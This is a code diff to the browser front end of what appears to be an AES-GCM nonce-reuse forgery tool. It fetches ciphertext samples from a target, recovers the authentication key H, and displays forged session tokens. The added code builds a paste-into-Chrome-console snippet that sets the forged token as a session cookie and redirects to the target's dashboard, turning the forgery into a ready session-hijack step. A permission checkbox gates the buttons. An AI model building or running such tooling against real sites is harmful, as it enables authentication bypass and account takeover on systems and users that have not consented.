@@ -4,6 +4,7 @@
   const $ = (id) => document.getElementById(id);
   let busy = false;
   let pollTimer = null;
+  let verifyTouched = false;
 
   async function api(path, options = {}) {
     const response = await fetch(path, options);
@@ -52,11 +53,33 @@
     log.scrollTop = log.scrollHeight;
   }
 
+  function sampleReady(index) {
+    return Boolean(
+      $(`sample-${index}-nonce`).value.trim() && $(`sample-${index}-tag`).value.trim()
+    );
+  }
+
   function updateButtons() {
     const allowed = $("authorized").checked && !busy;
-    $("auth-btn").disabled = !allowed;
-    $("nonce-btn").disabled = !allowed;
-    $("forge-btn").disabled = !allowed;
+    const first = sampleReady(1);
+    const both = first && sampleReady(2);
+    $("auth-btn").disabled = !(allowed && first);
+    $("nonce-btn").disabled = !(allowed && both);
+    $("forge-btn").disabled = !(allowed && both);
+    const hint = $("sample-hint");
+    if (hint) {
+      if (!first) {
+        hint.textContent =
+          "Step 1: click Fetch from target for Sample 1 first. Step 2: fetch Sample 2. Step 3: tick the permission box.";
+      } else if (!both) {
+        hint.textContent =
+          "Sample 1 is ready. Click Fetch from target for Sample 2 to enable Nonce reuse and Forge tag.";
+      } else if (!$("authorized").checked) {
+        hint.textContent = "Step 2: tick the permission box to enable the analysis buttons.";
+      } else {
+        hint.textContent = "Ready. Choose Check authentication, Nonce reuse, or Forge tag.";
+      }
+    }
   }
 
   async function loadConfig() {
@@ -79,6 +102,8 @@
       $("retries").value = config.retries ?? 2;
       $("sample-url").value = config.sample_url || "";
       $("config-note").textContent = `Report: ${config.report_path}`;
+      verifyTouched = false;
+      syncVerifyDefault(true);
       targetSummary();
     } catch (error) {
       addLog(`Could not load configuration: ${error.message}`);
@@ -91,6 +116,17 @@
       $("target-summary").textContent = url.origin;
     } catch {
       $("target-summary").textContent = "not set";
+    }
+  }
+
+  function syncVerifyDefault(force = false) {
+    if (!force && verifyTouched) return;
+    try {
+      const url = new URL($("oracle-url").value.trim());
+      const base = url.pathname.replace(/\/[^/]*$/, "");
+      $("verify-url").value = `${url.origin}${base}/dashboard`;
+    } catch {
+      /* the user is still typing */
     }
   }
 
@@ -186,6 +222,7 @@
       $(`sample-${index}-tag`).value = data.sample.tag || "";
       $(`sample-${index}-aad`).value = data.sample.aad || "";
       addLog(`Fetched sample ${index} for message ${JSON.stringify(message)}`);
+      updateButtons();
     } catch (error) {
       setStatus("Error", "error");
       addLog(`Could not fetch sample ${index}: ${error.message}`);
@@ -373,6 +410,26 @@
     return wrapper;
   }
 
+  function snippetRow(snippet, hint) {
+    const wrapper = el("div");
+    wrapper.append(el("p", "muted small", hint));
+    const row = el("div", "token-row");
+    row.append(el("code", "console-snippet", snippet), copyButton(snippet));
+    wrapper.append(row);
+    return wrapper;
+  }
+
+  function chromeConsoleSnippet(result) {
+    const details = result.details || {};
+    const cookieName = details.cookie_name || "gcm_session";
+    const verifyUrl = details.verify_url || "";
+    const secure = String(verifyUrl).startsWith("https://") ? "; Secure" : "";
+    return (
+      `document.cookie = "${cookieName}=${details.forged_token}; path=/${secure}; SameSite=Lax";\n` +
+      `location.href = "${verifyUrl}";`
+    );
+  }
+
   function keyValues(entries) {
     const list = el("dl", "key-value");
     for (const [label, value] of entries) {
@@ -387,6 +444,7 @@
   function renderResult(job) {
     const result = job.result || {};
     setOutcome(result.outcome || "UNKNOWN", outcomeClass(result.outcome));
+    setStatus(result.outcome || "Done", outcomeClass(result.outcome));
     const body = $("result-body");
     body.replaceChildren();
 
@@ -432,6 +490,14 @@
     if (details.forged_token) {
       body.append(el("h3", null, "Forged authenticated message"));
       body.append(tokenRow(details.forged_token, "nonce.ciphertext.tag (hex)"));
+      if (details.verify_url) {
+        body.append(
+          snippetRow(
+            chromeConsoleSnippet(result),
+            "Test it in Chrome: open the target site, press F12 → Console, paste this, then press Enter:"
+          )
+        );
+      }
       body.append(
         keyValues([
           ["Recovered H", details.recovered_h],
@@ -458,14 +524,28 @@
   }
 
   function init() {
-    $("reload-config").addEventListener("click", loadConfig);
+    $("reload-config").addEventListener("click", () => loadConfig());
     $("authorized").addEventListener("change", updateButtons);
-    $("oracle-url").addEventListener("input", targetSummary);
+    $("oracle-url").addEventListener("input", () => {
+      targetSummary();
+      syncVerifyDefault();
+    });
+    $("verify-url").addEventListener("input", () => {
+      verifyTouched = true;
+    });
     $("auth-btn").addEventListener("click", () => startJob("auth"));
     $("nonce-btn").addEventListener("click", () => startJob("nonce-reuse"));
     $("forge-btn").addEventListener("click", () => startJob("forge"));
     $("sample-1-fetch").addEventListener("click", () => fetchSample(1));
     $("sample-2-fetch").addEventListener("click", () => fetchSample(2));
+    for (const id of [
+      "sample-1-nonce",
+      "sample-1-tag",
+      "sample-2-nonce",
+      "sample-2-tag",
+    ]) {
+      $(id).addEventListener("input", updateButtons);
+    }
     $("clear-log").addEventListener("click", () => {
       $("log").textContent = "";
     });
